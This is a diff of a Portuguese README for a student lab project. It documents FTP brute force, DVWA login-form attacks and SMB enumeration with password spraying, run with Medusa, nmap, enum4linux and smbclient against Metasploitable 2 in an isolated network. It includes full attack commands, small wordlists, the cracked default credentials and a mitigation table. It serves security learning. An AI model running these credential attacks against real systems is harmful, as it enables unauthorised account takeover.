@@ -1,115 +1,109 @@
-# Simulação e Prevenção de Ataques de Força Bruta com Kali Linux e Medusa
+# Força Bruta e Password Spraying com Kali Linux e Medusa
 
-![Kali Linux](https://img.shields.io/badge/Kali%20Linux-557C94?style=for-the-badge&logo=kalilinux&logoColor=white)
-![VirtualBox](https://img.shields.io/badge/VirtualBox-183A61?style=for-the-badge&logo=virtualbox&logoColor=white)
-![Medusa](https://img.shields.io/badge/Ferramenta-Medusa%20v2.3-red?style=for-the-badge)
-![Status](https://img.shields.io/badge/Status-FTP%20Documentado-success?style=for-the-badge)
-![Uso Ético](https://img.shields.io/badge/Ambiente-Laboratório%20Controlado-blue?style=for-the-badge)
+![Kali Linux](https://img.shields.io/badge/Kali%20Linux-557C94?style=flat-square&logo=kalilinux&logoColor=white)
+![VirtualBox](https://img.shields.io/badge/VirtualBox-183A61?style=flat-square&logo=virtualbox&logoColor=white)
+![Medusa v2.3](https://img.shields.io/badge/Medusa-v2.3-b91c1c?style=flat-square)
+![Ambiente](https://img.shields.io/badge/Ambiente-Laboratório%20Isolado-334155?style=flat-square)
 
-> **Projeto prático desenvolvido para o desafio da [DIO (Digital Innovation One)](https://www.dio.me/)**, documentando testes controlados de força bruta, automação de login web e *password spraying* com **Kali Linux**, **Medusa**, **Metasploitable 2** e **DVWA**, acompanhados de recomendações práticas de mitigação e defesa.
-
----
+Projeto prático do desafio da [DIO (Digital Innovation One)](https://www.dio.me/). Montei um laboratório local com **Kali Linux**, **Metasploitable 2** e **DVWA** para testar credenciais em três frentes — **FTP**, **formulário web** e **SMB** — usando o **Medusa**, documentar o que aconteceu em cada execução e levantar as proteções que evitariam esse tipo de acesso.
 
 ## Sumário
 
-- [Aviso Ético e Escopo](#aviso-ético-e-escopo)
-- [Objetivos de Aprendizagem](#objetivos-de-aprendizagem)
-- [Tecnologias e Ferramentas](#tecnologias-e-ferramentas)
+- [Aviso Ético](#aviso-ético)
+- [Ambiente e Ferramentas](#ambiente-e-ferramentas)
 - [Estrutura do Repositório](#estrutura-do-repositório)
-- [Arquitetura e Configuração do Ambiente](#arquitetura-e-configuração-do-ambiente)
 - [Reconhecimento Inicial](#reconhecimento-inicial)
-- [Cenários Executados](#cenários-executados)
+- [Cenários Testados](#cenários-testados)
   - [1. Força Bruta em FTP](#1-força-bruta-em-ftp)
-  - [2. Automação em Formulário Web (DVWA)](#2-automação-em-formulário-web-dvwa)
-  - [3. Enumeração de Usuários e Password Spraying em SMB](#3-enumeração-de-usuários-e-password-spraying-em-smb)
-- [Matriz de Riscos e Medidas de Mitigação](#matriz-de-riscos-e-medidas-de-mitigação)
-- [Aprendizados e Próximos Passos](#aprendizados-e-próximos-passos)
+  - [2. Força Bruta em Formulário Web (DVWA)](#2-força-bruta-em-formulário-web-dvwa)
+  - [3. Enumeração SMB e Password Spraying](#3-enumeração-smb-e-password-spraying)
+- [Riscos e Mitigações](#riscos-e-mitigações)
+- [O Que Aprendi](#o-que-aprendi)
 - [Referências](#referências)
 - [Autor](#autor)
 
----
+## Aviso Ético
 
-## Aviso Ético e Escopo
+Todos os testes aqui foram feitos apenas para estudo, dentro de uma rede virtual isolada (*Host-Only*) no VirtualBox, contra máquinas intencionalmente vulneráveis (**Metasploitable 2** e **DVWA**). Não execute nada disso fora de um ambiente próprio ou sem autorização explícita.
 
-> **ATENÇÃO:** Todos os procedimentos descritos neste repositório têm finalidade exclusivamente **educacional e defensiva**, executados em um **laboratório virtual isolado** (*Host-Only Network*) com máquinas deliberadamente vulneráveis (**Metasploitable 2** e **DVWA**).
+## Ambiente e Ferramentas
 
----
-
-## Objetivos de Aprendizagem
-
-- Compreender como funcionam ataques de força bruta e *password spraying* em diferentes serviços (**FTP**, **HTTP/Web** e **SMB**);
-- Utilizar o **Kali Linux** e o **Medusa** para auditoria de credenciais em ambiente controlado;
-- Documentar metodologia, comandos, wordlists e validações de forma técnica e reprodutível;
-- Identificar vulnerabilidades comuns de autenticação e propor **medidas eficazes de mitigação e hardening**;
-- Organizar evidências e documentação em um portfólio técnico no GitHub.
-
----
-
-## Tecnologias e Ferramentas
-
-| Categoria | Ferramenta / Recurso | Finalidade |
-| :--- | :--- | :--- |
-| Virtualização | VirtualBox | Isolamento das VMs em rede interna (*Host-Only*) |
-| Máquina Atacante | Kali Linux | Sistema operacional para testes de segurança |
-| Máquina Alvo | Metasploitable 2 | Ambiente Linux intencionalmente vulnerável |
-| Aplicação Web | DVWA (*Damn Vulnerable Web Application*) | Testes de autenticação em formulário web |
-| Conectividade | `ping` | Validação inicial de alcance do IP alvo |
-| Reconhecimento | Nmap 7.98 | Descoberta de portas abertas e versões de serviços |
-| Enumeração SMB | `enum4linux` / `smbclient` | Enumeração de compartilhamentos e usuários em SMB |
-| Auditoria de Credenciais | Medusa v2.3 | Execução modular e paralela de força bruta e *password spraying* |
-
----
-
-
-## Arquitetura e Configuração do Ambiente
-
-As duas máquinas virtuais foram configuradas no **VirtualBox** utilizando uma rede **Host-Only** (`192.168.56.0/24`), garantindo isolamento entre o laboratório e a rede externa.
+Configurei duas VMs no **VirtualBox** na mesma rede **Host-Only** (`192.168.56.0/24`), sem exposição externa.
 
 ```mermaid
 flowchart LR
-    Host["Máquina Host<br/>(VirtualBox - Rede Host-Only)"]
-    Kali["Kali Linux<br/>Atacante<br/>IP: 192.168.56.x"]
-    Target["Metasploitable 2<br/>Alvo (FTP / SSH / HTTP / SMB)<br/>IP: 192.168.56.101"]
+    Host["Máquina Host<br/>(VirtualBox - Host-Only)"]
+    Kali["Kali Linux<br/>IP: 192.168.56.x"]
+    Target["Metasploitable 2<br/>IP: 192.168.56.101<br/>(FTP / SSH / HTTP / SMB)"]
 
     Host --- Kali
     Host --- Target
-    Kali -- "ping / Nmap / Medusa<br/>(Portas 21, 22, 80, 139, 445)" --> Target
+    Kali -- "ping / Nmap / Medusa<br/>Portas 21, 22, 80, 139, 445" --> Target
 ```
 
-### Tabela de Endereçamento
-
-| Máquina Virtual | Função | Rede (VirtualBox) | Endereço IP |
+| VM | Papel | Rede | Endereço IP |
 | :--- | :--- | :--- | :--- |
-| **Kali Linux** | Atacante / Auditoria | Host-Only | Rede `192.168.56.0/24` |
+| **Kali Linux** | Origem dos testes | Host-Only | `192.168.56.0/24` |
 | **Metasploitable 2** | Alvo (FTP, SSH, DVWA, SMB) | Host-Only | `192.168.56.101` |
 
----
+| Ferramenta | Uso no laboratório |
+| :--- | :--- |
+| VirtualBox | Isolamento das VMs em rede interna |
+| `ping` | Confirmação de conectividade com o alvo |
+| Nmap 7.98 | Descoberta de portas abertas e versões de serviços |
+| Medusa v2.3 | Testes automatizados de autenticação (FTP, HTTP e SMB) |
+| `enum4linux` / `smbclient` | Enumeração de usuários e validação de acesso SMB |
+
+## Estrutura do Repositório
+
+```text
+.
+├── docs/
+│   └── mitigacoes.md
+├── images/
+│   ├── README.md
+│   ├── 01-ping-conectividade.png
+│   ├── 02-nmap-recon.png
+│   ├── 03-ftp-medusa.jpg
+│   ├── 04-ftp-login.png
+│   ├── 05-dvwa-inspect.png
+│   ├── 06-dvwa-login-failed.png
+│   ├── 07-dvwa-medusa.jpg
+│   ├── 08-dvwa-login.png
+│   ├── 09-smb-enumeracao.png
+│   └── 10-smb-spraying.png
+├── wordlists/
+│   ├── users.txt
+│   └── pass.txt
+├── LICENSE
+└── README.md
+```
 
 ## Reconhecimento Inicial
 
-### 1. Teste de conectividade (`ping`)
+### Teste de conectividade (`ping`)
 
-O primeiro passo foi enviar **3 pacotes ICMP** para confirmar se o host alvo estava acessível na rede interna:
+Comecei disparando 3 pacotes ICMP para confirmar que o alvo respondia na rede interna:
 
 ```bash
 ping -c 3 192.168.56.101
 ```
 
-**Resultado:** `3 packets transmitted, 3 received, 0% packet loss` (`ttl=64`, `rtt min/avg/max = 0.515/6.862/19.521 ms`), confirmando conectividade direta com a VM alvo.
+Resultado: `3 packets transmitted, 3 received, 0% packet loss` (`ttl=64`, `rtt min/avg/max = 0.515/6.862/19.521 ms`).
 
 ![Teste de conectividade com ping -c 3](images/01-ping-conectividade.png)
 
-### 2. Varredura de portas conhecidas (`nmap`)
+### Varredura de portas (`nmap`)
 
-Com o IP acessível, executamos o **Nmap** com detecção de versões (`-sV`) nas portas mais comuns do laboratório (`21, 22, 80, 445, 139`):
+Com o host acessível, rodei o Nmap com detecção de versões (`-sV`) nas portas usadas no laboratório:
 
 ```bash
 nmap -sV -p 21,22,80,445,139 192.168.56.101
 ```
 
-**Serviços identificados (Nmap 7.98 — latência `0.0010s`, duração `12.24s`):**
+Saída do Nmap 7.98 (latência `0.0010s`, tempo total `12.24s`), sistema identificado como `Unix, Linux` (`cpe:/o:linux:linux_kernel`):
 
-| Porta | Estado | Serviço | Versão Detectada |
+| Porta | Estado | Serviço | Versão detectada |
 | :--- | :--- | :--- | :--- |
 | `21/tcp` | `open` | `ftp` | `vsftpd 2.3.4` |
 | `22/tcp` | `open` | `ssh` | `OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)` |
@@ -117,55 +111,42 @@ nmap -sV -p 21,22,80,445,139 192.168.56.101
 | `139/tcp` | `open` | `netbios-ssn` | `Samba smbd 3.X - 4.X (workgroup: WORKGROUP)` |
 | `445/tcp` | `open` | `netbios-ssn` | `Samba smbd 3.X - 4.X (workgroup: WORKGROUP)` |
 
-Sistema operacional identificado pelo Nmap: `Unix, Linux` (`cpe:/o:linux:linux_kernel`).
-
 ![Varredura Nmap nas portas 21, 22, 80, 445 e 139](images/02-nmap-recon.png)
 
----
-
-## Cenários Executados
+## Cenários Testados
 
 ### 1. Força Bruta em FTP
 
-**Objetivo:** Confirmar a disponibilidade do serviço FTP na porta `21`, preparar listas de usuários e senhas (`.txt`) e automatizar tentativas de autenticação com o **Medusa** para validar o impacto de credenciais fracas.
+#### Etapa A — Verificação do serviço
 
-#### Etapa A — Verificação do serviço FTP
+Antes de automatizar, testei a porta `21` manualmente com `ftp 192.168.56.101`. O servidor respondeu com o banner `220 (vsFTPd 2.3.4)` e pediu credenciais, confirmando que aceitava login direto.
 
-Antes do ataque, é possível testar o serviço executando `ftp` seguido do IP do alvo:
+#### Etapa B — Wordlists
 
-```bash
-ftp 192.168.56.101
-```
-
-Quando o serviço está disponível, ele retorna o banner `220 (vsFTPd 2.3.4)` e solicita login/senha, confirmando a possibilidade de conexão.
-
-#### Etapa B — Criação das wordlists (`.txt`)
-
-Em seguida, criamos dois arquivos de texto — um com possíveis usuários (`users.txt`) e outro com possíveis senhas (`pass.txt`):
+Criei duas listas pequenas com usuários e senhas comuns:
 
 ```bash
 echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 ```
 
-Os mesmos arquivos estão versionados neste repositório em [`wordlists/users.txt`](./wordlists/users.txt) e [`wordlists/pass.txt`](./wordlists/pass.txt).
+Os arquivos também estão versionados em [`wordlists/users.txt`](./wordlists/users.txt) e [`wordlists/pass.txt`](./wordlists/pass.txt).
 
-> **Observação:** Em ambas as abordagens (com validação manual via `ftp` ou de forma automatizada com o **Medusa**), o teste parte dessas listas de possíveis logins e senhas.
+#### Etapa C — Execução com Medusa
 
-#### Etapa C — Execução do ataque com Medusa
+Rodei o módulo `ftp` com 6 threads em paralelo (`-t 6`):
 
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ```
 
-**Detalhamento das flags utilizadas:**
-- `-h 192.168.56.101` — endereço IP da máquina alvo;
-- `-U users.txt` — arquivo `.txt` com a lista de usuários;
-- `-P pass.txt` — arquivo `.txt` com a lista de senhas;
-- `-M ftp` — módulo/protocolo alvo (FTP);
-- `-t 6` — quantidade de **threads simultâneas** (6 conexões em paralelo para acelerar os testes).
+Flags usadas:
+- `-h`: IP do alvo;
+- `-U` / `-P`: listas de usuários e senhas;
+- `-M ftp`: módulo do protocolo FTP;
+- `-t 6`: número de threads simultâneas.
 
-**Resultado obtido (Medusa v2.3):**
+Saída do Medusa v2.3:
 
 ```text
 2026-12-19 18:10:58 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
@@ -173,161 +154,140 @@ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 
 ![Criação das wordlists e execução do Medusa no módulo FTP](images/03-ftp-medusa.jpg)
 
-#### Etapa D — Validação de acesso no FTP
+#### Etapa D — Validação manual
 
-Com as credenciais retornadas pelo Medusa, realizamos a conexão manual para confirmar o acesso:
+Testei a credencial retornada diretamente pelo cliente FTP:
 
 ```bash
 ftp 192.168.56.101
 ```
 
-- **Usuário validado:** `msfadmin`
-- **Senha validada:** `msfadmin`
-- **Resposta do servidor:** `230 Login successful.` → `Remote system type is UNIX.` → prompt `ftp>` aberto.
+Com `msfadmin` / `msfadmin`, o servidor respondeu `230 Login successful.` → `Remote system type is UNIX.` e liberou o prompt `ftp>`.
 
 ![Validação manual de login FTP com sucesso](images/04-ftp-login.png)
 
-> **Impacto:** Uma vez autenticado, o atacante obtém acesso aos recursos permitidos àquela conta via FTP (podendo visualizar, baixar ou enviar arquivos). Dependendo da hierarquia e dos privilégios do usuário comprometido — ou de falhas em versões legadas como `vsftpd 2.3.4` — o acesso pode evoluir para um nível elevado de controle sobre o sistema.
-
----
+O impacto aqui vai além de ler arquivos: dependendo das permissões da conta — ou de falhas conhecidas em versões antigas como `vsftpd 2.3.4` — o acesso pode evoluir para controle bem mais amplo da máquina.
 
 ### 2. Força Bruta em Formulário Web (DVWA)
 
-**Objetivo:** Inspecionar a requisição de login da aplicação web **DVWA** (`http://192.168.56.101/dvwa/login.php`) para identificar os parâmetros enviados ao servidor e a mensagem de erro, preparar as wordlists (`.txt`) e automatizar tentativas de autenticação com o **Medusa**.
+#### Etapa A — Inspeção da requisição
 
-#### Etapa A — Inspeção da requisição e da mensagem de erro
+Abri o DVWA (`http://192.168.56.101/dvwa/login.php`) e enviei um login falso (`user` / `senha123`) com o DevTools aberto em **Network** para ver o formato esperado pelo servidor:
 
-Antes de montar o comando no Medusa, utilizamos as ferramentas de desenvolvedor do navegador (**F12 → aba Network**) ao submeter um login de teste na página do DVWA:
-
-- **Endpoint alvo:** `login.php` (método HTTP `POST`, retorno `302` após o envio);
-- **Parâmetros esperados (*Form data*):** `username`, `password` e `Login=Login`;
-- **Mensagem de falha exibida na tela:** `Login failed` (utilizada como referência para diferenciar tentativas inválidas de acessos bem-sucedidos).
+- **Endpoint:** `login.php` (método `POST`, resposta `302` ao submeter);
+- **Form data:** `username`, `password` e `Login=Login`;
+- **Mensagem de falha na tela:** `Login failed` (além de o rodapé da própria página mostrar a dica `Hint: default username is 'admin' with password 'password'`).
 
 ![Inspeção dos parâmetros da requisição de login no DVWA](images/05-dvwa-inspect.png)
 
 ![Mensagem de erro Login failed no formulário do DVWA](images/06-dvwa-login-failed.png)
 
-#### Etapa B — Criação das wordlists (`.txt`)
+#### Etapa B — Wordlists
 
-Em seguida, preparamos os arquivos de texto contendo os possíveis usuários (`users.txt`) e senhas (`pass.txt`):
+Reutilizei os mesmos arquivos `users.txt` e `pass.txt` criados na etapa de FTP:
 
 ```bash
 echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
-
-### 3. Enumeração de Usuários e Password Spraying em SMB
-
-> *Seção pronta para receber suas evidências/resultados específicos de SMB (se realizados na aula).*
-
-**Objetivo:** Enumerar usuários no serviço SMB (`139`/`445` — `Samba smbd 3.X - 4.X`) e executar *password spraying* com uma lista curta de senhas comuns.
-
-**Comandos de referência:**
-
-```bash
-# Etapa A — Enumeração de usuários
-enum4linux -U 192.168.56.101
-
-# Alternativa para listar compartilhamentos sem autenticação
-smbclient -L //192.168.56.101 -N
-
-# Etapa B — Password spraying com Medusa
-medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/spray_passwords.txt -M smbnt -t 2
-
-# Etapa C — Validação manual
-smbclient -L //192.168.56.101 -U <USUARIO_ENCONTRADO>
 ```
 
-> **Diferença prática:** Enquanto a força bruta tradicional testa *muitas senhas em um usuário*, o **password spraying** testa *poucas senhas comuns em muitos usuários*, buscando contornar políticas simples de bloqueio de conta (*account lockout*).
+#### Etapa C — Execução com Medusa
 
----
+Tentei rodar o Medusa contra o endpoint `login.php` usando o módulo `-M http`:
 
-### 3. Ataque em Cadeia: Enumeração SMB e Password Spraying
+```bash
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+  -m 'FAIL=Login failed' -t 6
+```
 
-**Objetivo:** Encadear uma fase de reconhecimento no serviço **SMB** (`192.168.56.101`, portas `139`/`445`) para identificar usuários válidos com o **enum4linux**, usar essas contas em um teste de *password spraying* com o **Medusa** e, ao encontrar credenciais válidas, verificar o nível de privilégio da conta com o **smbclient**.
+No print real da execução houve também um problema de aspas/crase na linha de comando somado ao uso do módulo `-M http` em vez de `-M web-form`. Por causa disso, o Medusa v2.3 recusou `PAGE` e `FAIL=Login failed` e marcou várias combinações como sucesso:
 
-#### Etapa A — Enumeração de usuários com `enum4linux`
+```text
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FAIL=Login failed.
+...
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: password [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: msfadmin [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: password [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: 123456 [SUCCESS]
+2026-12-19 20:06:44 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: msfadmin Password: 123456 [SUCCESS]
+2026-12-19 20:06:45 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: qwerty [SUCCESS]
+2026-12-19 20:06:45 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: user Password: 123456 [SUCCESS]
+```
 
-O primeiro passo consiste em consultar o serviço SMB do alvo com o `enum4linux` e salvar a saída em um arquivo de texto (`.txt`) para extrair e validar a lista de usuários presentes no sistema:
+![Execução do Medusa no módulo HTTP contra o login do DVWA](images/07-dvwa-medusa.jpg)
+
+> Isso virou uma lição prática boa: quando o filtro de erro não é aplicado direito, a ferramenta cospe falsos positivos sem parar. Em formulários HTML no Medusa, vale conferir os parâmetros aceitos pelo módulo `-M web-form` (`medusa -M web-form -q`) e **sempre** confirmar manualmente antes de considerar uma credencial válida.
+
+#### Etapa D — Validação manual
+
+Testando no navegador, a credencial válida foi `admin` / `password`. O painel abriu com a mensagem `You have logged in as 'admin'`, dando acesso a todos os módulos do DVWA (`Command Execution`, `File Inclusion`, `SQL Injection`, `Upload`, entre outros).
+
+![Validação manual de login bem-sucedido no DVWA](images/08-dvwa-login.png)
+
+### 3. Enumeração SMB e Password Spraying
+
+#### Etapa A — Enumeração de usuários (`enum4linux`)
+
+Em vez de chutar logins às cegas, rodei o `enum4linux` contra o serviço Samba (`139`/`445`) e salvei a saída em arquivo de texto para extrair as contas válidas:
 
 ```bash
 enum4linux -U 192.168.56.101 | tee enum4linux_output.txt
 ```
 
-**Detalhamento do comando:**
-- `-U` — foca na enumeração de contas de usuário via SMB/RPC;
-- `192.168.56.101` — endereço IP da máquina alvo no laboratório;
-- `| tee enum4linux_output.txt` — exibe o resultado na tela e salva simultaneamente o *output* em arquivo de texto para consulta e extração dos usuários.
+O comando retornou **35 usuários** do sistema no formato `user:[nome] rid:[hex]`, incluindo contas comuns e de serviço como `root` (`0x3e8`), `msfadmin` (`0xbb8`), `user` (`0xbba`), `service` (`0xbbc`), `postgres` (`0x4c0`), `mysql` (`0x4c2`), `tomcat55` (`0x4c4`) e `ftp` (`0x4be`).
 
 ![Enumeração de usuários SMB com enum4linux](images/09-smb-enumeracao.png)
 
-#### Etapa B — Preparação das listas de usuários e senhas
+#### Etapa B — Preparação das listas
 
-A partir dos usuários identificados no arquivo gerado na etapa anterior, montamos o conjunto de arquivos para o **Medusa**:
+A partir desse resultado, separei:
+- **1 arquivo de usuários** (`users_smb.txt`) com as contas coletadas na enumeração;
+- **2 arquivos curtos de senhas** (`pass1.txt` e `pass2.txt`) para o *password spraying* — testar poucas senhas comuns contra vários usuários, em vez de bombardear uma única conta.
 
-- **1 arquivo de usuários** (`users_smb.txt`) — contendo apenas as contas válidas confirmadas na enumeração;
-- **2 arquivos de senhas** (`pass_smb_1.txt` e `pass_smb_2.txt`) — com listas curtas e direcionadas de senhas comuns, adotando a estratégia de *password spraying* (testar poucas senhas contra vários usuários para reduzir o risco de bloqueio de contas).
+#### Etapa C — Password spraying com Medusa (`smbnt`)
 
-> **Observação:** Como a flag `-P` do Medusa aceita um arquivo de senhas por execução, as duas listas podem ser executadas em rodadas separadas (mantendo o volume de tentativas baixo por execução) ou unificadas antes do comando.
-
-#### Etapa C — Execução do *Password Spraying* com Medusa
-
-Com o arquivo de usuários enumerados e as listas de senhas preparados, executamos o **Medusa** utilizando o módulo **SMB** (`-M smbnt`):
+Como `-P` recebe um arquivo por execução, rodei o módulo `smbnt` em rodadas separadas usando cada lista de senhas:
 
 ```bash
-# Primeira lista de senhas
-medusa -h 192.168.56.101 -U users_smb.txt -P pass_smb_1.txt -M smbnt -t 6
-
-# Segunda lista de senhas (se executada em rodada separada)
-medusa -h 192.168.56.101 -U users_smb.txt -P pass_smb_2.txt -M smbnt -t 6
+medusa -h 192.168.56.101 -U users_smb.txt -P pass1.txt -M smbnt -t 6
+medusa -h 192.168.56.101 -U users_smb.txt -P pass2.txt -M smbnt -t 6
 ```
 
-**Detalhamento das flags utilizadas:**
-- `-h 192.168.56.101` — endereço IP da máquina alvo;
-- `-U users_smb.txt` — arquivo `.txt` com os usuários obtidos via `enum4linux`;
-- `-P pass_smb_1.txt` / `pass_smb_2.txt` — arquivos `.txt` com as senhas pré-definidas;
-- `-M smbnt` — módulo alvo (autenticação SMB/NTLM);
-- `-t 6` — número de **threads simultâneas**.
+Quando uma combinação bate no SMB, o Medusa exibe a linha `ACCOUNT FOUND` indicando a conta e a senha válidas.
 
-Quando uma combinação válida é encontrada, o Medusa sinaliza o sucesso na saída com a linha `ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: ... Password: ... [SUCCESS]`.
+![Execução do password spraying SMB com Medusa](images/10-smb-spraying.png)
 
-![Execução do password spraying SMB com Medusa e validação de acesso](images/10-smb-spraying.png)
+#### Etapa D — Teste de privilégio com `smbclient`
 
-#### Etapa D — Validação de acesso e privilégios administrativos com `smbclient`
-
-Com a conta retornada pelo Medusa, utilizamos o `smbclient` para listar os compartilhamentos disponíveis e testar se as credenciais encontradas possuem privilégios administrativos (por exemplo, tentando acessar compartilhamentos restritos/administrativos como `ADMIN$` ou demais recursos listados):
+Com a conta retornada pelo Medusa, o passo final é listar os compartilhamentos disponíveis e testar se o usuário tem acesso a recursos restritos ou administrativos:
 
 ```bash
-# Listar os compartilhamentos disponíveis para a conta encontrada
-smbclient -L //192.168.56.101 -U usuario_encontrado
-
-# Testar acesso a compartilhamento administrativo
-smbclient //192.168.56.101/ADMIN$ -U usuario_encontrado
+smbclient -L //192.168.56.101 -U conta_encontrada
 ```
 
-- Se o acesso for negado (`NT_STATUS_ACCESS_DENIED`), trata-se de uma conta sem privilégios administrativos sobre aquele compartilhamento;
-- Se o prompt `smb: \>` for aberto, o acesso ao recurso restrito é confirmado — evidenciando privilégios elevados ou permissão indevida no compartilhamento.
+Se a tentativa em um compartilhamento restrito retornar `NT_STATUS_ACCESS_DENIED`, a conta não tem privilégio para ele; se abrir o prompt `smb: \>`, o acesso administrativo ou a permissão indevida fica confirmada.
 
-## Matriz de Riscos e Medidas de Mitigação
+## Riscos e Mitigações
 
-| Cenário | Vulnerabilidade / Risco | Impacto | Principais Mitigações |
+| Cenário | Problema observado | Impacto | Como mitigar |
 | :--- | :--- | :--- | :--- |
-| **FTP (Porta 21)** | Credenciais fracas (`msfadmin`/`msfadmin`), ausência de limite de tentativas, serviço legado (`vsftpd 2.3.4`) e tráfego em texto claro | Alto — acesso a arquivos, possível comprometimento conforme privilégios e captura de credenciais na rede | Substituir por **SFTP/FTPS**, atualizar/remover serviços legados, exigir senhas fortes, bloquear tentativas repetidas (*Fail2ban*) e restringir acesso via firewall/VPN |
-| **DVWA / Web Form (Porta 80)** | Ausência de *rate limiting*, CAPTCHA, bloqueio temporário e MFA; uso de método `GET` (expondo senha na URL/logs) | Alto — comprometimento de contas web e exposição de senhas em logs | Usar **`POST` + HTTPS**, implementar *rate limiting*, bloqueio progressivo, MFA, proteção CSRF e políticas de senha forte |
-| **SMB (Portas 139/445)** | Enumeração anônima de usuários, compartilhamentos expostos e senhas reutilizadas/fracas | Crítico — movimentação lateral e acesso indevido a recursos internos | Desabilitar SMBv1 e sessões nulas (*null sessions*), ativar **SMB Signing**, restringir portas 139/445 à rede interna, aplicar menor privilégio e monitorar eventos de logon |
+| **FTP (`21`)** | Credencial fraca (`msfadmin`/`msfadmin`), sem limite de tentativas, `vsftpd 2.3.4` desatualizado e tráfego em texto claro | Alto — acesso a arquivos e risco de exploração da versão antiga | Trocar por **SFTP/FTPS**, atualizar ou desativar serviços legados, exigir senhas fortes, usar *Fail2ban* e restringir acesso via firewall/VPN |
+| **DVWA / Login (`80`)** | `login.php` via `POST` sobre **HTTP** (sem TLS), sem *rate limiting*, bloqueio temporário, CAPTCHA ou MFA; credencial padrão `admin`/`password` com dica na tela | Alto — tomada de conta administrativa e tráfego legível na rede | Ativar **HTTPS**, implementar *rate limiting*, bloqueio progressivo e MFA, remover credenciais padrão/dicas e manter proteção CSRF *(obs.: no módulo interno Brute Force do DVWA também há uso de `GET`, que expõe parâmetros na URL e em logs)* |
+| **SMB (`139`/`445`)** | Enumeração anônima de 35 contas e exposição a *password spraying* com senhas fracas | Crítico — movimentação lateral e acesso indevido a compartilhamentos | Desabilitar SMBv1 e sessões nulas (*null sessions*), ativar **SMB Signing**, restringir portas `139`/`445` à rede interna, aplicar menor privilégio e monitorar falhas de logon |
 
-Para recomendações técnicas aprofundadas, consulte [`docs/mitigacoes.md`](./docs/mitigacoes.md).
+Detalhes adicionais em [`docs/mitigacoes.md`](./docs/mitigacoes.md).
 
----
+## O Que Aprendi
 
-## Aprendizados
-
-**Principais aprendizados:**
-- Fluxo estruturado de auditoria em laboratório: validação de conectividade (`ping`) → reconhecimento de portas e versões (`nmap`) → confirmação do serviço → criação de wordlists → teste automatizado (`medusa`) → validação manual do acesso;
-- Impacto real de credenciais padrão/fracas (`msfadmin:msfadmin`) em serviços expostos sem limite de tentativas;
-- Como o uso de threads (`-t 6`) acelera testes de força bruta contra serviços sem proteção;
-- Por que a defesa eficaz depende de **defesa em profundidade**: senhas fortes + MFA + *rate limiting* + atualização de serviços + monitoramento + segmentação de rede.
-
----
+- **FTP (`21`):** com `vsftpd` aberto e senha igual ao nome de usuário (`msfadmin:msfadmin`), 6 threads no Medusa acharam o acesso na hora. O que mais pesa não é só a ferramenta, mas deixar um serviço legado exposto sem bloqueio de tentativas.
+- **DVWA (`80`):** inspecionar o `POST` no DevTools mostra o quão simples é mapear um formulário de login, mas o erro com `-M http` no Medusa v2.3 deixou claro o perigo de confiar em saída automatizada sem conferir — os `WARNING: Invalid method` viraram nove falsos positivos seguidos, e só validando no navegador separei o acesso real (`admin:password`).
+- **SMB (`139`/`445`):** encadear `enum4linux` + Medusa muda o jogo porque você já entra sabendo os 35 usuários existentes na máquina em vez de desperdiçar tentativa com nomes aleatórios. No lado defensivo, cortar a enumeração anônima já atrapalha bastante o *spraying*.
+- **Visão geral de defesa:** uma medida isolada raramente segura o ataque. Senha forte, MFA, *rate limiting*, serviços atualizados, HTTPS/SFTP e monitoramento precisam trabalhar juntos.
 
 ## Referências
 
@@ -338,12 +298,10 @@ Para recomendações técnicas aprofundadas, consulte [`docs/mitigacoes.md`](./d
 - [Nmap — Manual Oficial](https://nmap.org/book/)
 - [OWASP Authentication Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html)
 
----
-
 ## Autor
 
 **Patrick Machado dos Santos**
 
-[![GitHub](https://img.shields.io/badge/GitHub-stizie-100000?style=flat&logo=github&logoColor=white)](https://github.com/stizie)
+[![GitHub](https://img.shields.io/badge/GitHub-stizie-181717?style=flat-square&logo=github&logoColor=white)](https://github.com/stizie)
 
-Projeto sob a licença [MIT](./LICENSE).
+Licenciado sob [MIT](./LICENSE).
